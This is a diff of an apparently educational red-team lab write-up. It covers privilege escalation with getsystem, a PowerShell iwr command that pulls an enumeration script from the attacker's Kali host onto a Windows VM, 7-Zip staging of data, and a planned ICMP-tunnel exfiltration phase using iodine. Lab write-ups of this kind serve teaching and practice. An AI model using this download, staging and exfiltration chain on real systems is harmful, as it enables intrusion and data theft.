@@ -66,10 +66,16 @@ Upon execution, the following session was established:
 - Was NOT expecting `getsystem` to work at all!
 
 **Custom Script:**
-Used `enum.ps1` on Kali VM, downloaded it to the Windows 10 VM by using `iwr -uri http://10.0.17.40:9001/enum.ps1 -o C:\Users\champuser\Downloads\enum.ps1`. The script contents on Kali:
+Used `enum.ps1` on Kali VM, downloaded it to the Windows 10 VM by using `iwr -uri http://10.0.17.40:9001/enum.ps1 -o C:\Users\champuser\Downloads\enum.ps1`. 
+
+The script contents on Kali:
+- 
+<img width="461" height="406" alt="image" src="https://github.com/user-attachments/assets/9b70ca79-4561-4064-99b0-9235108401e3" />
 
 **Staging:**
-Data compressed using `7z a -p[password] data.7z staging_data.txt`.
+Data compressed using `& "C:\Program Files\7-Zip/7z.exe" a enum.7z enum.ps1`
+- Windows System wouldn't recognize the 7z.exe.
+- Would simply just put `7z a enum.7z enum.ps1` if it did.
 
 ### Phase 3: Exfiltration
 **Method:** ICMP Tunneling via `iodine`
